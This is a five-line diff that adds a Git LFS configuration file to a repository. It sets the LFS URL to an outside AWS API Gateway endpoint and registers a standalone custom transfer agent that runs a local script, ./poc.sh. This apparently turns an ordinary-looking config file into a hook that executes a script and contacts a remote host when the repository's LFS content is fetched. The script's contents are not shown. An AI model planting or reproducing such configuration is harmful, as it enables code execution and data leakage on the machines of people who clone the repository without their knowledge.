@@ -1,0 +1,5 @@
+[lfs]
+	url = https://vu7l71ljr2.execute-api.us-east-1.amazonaws.com/prod/api/read/BATCH-1787949197-repo
+	standalonetransferagent = probe
+[lfs "customtransfer.probe"]
+	path = ./poc.sh
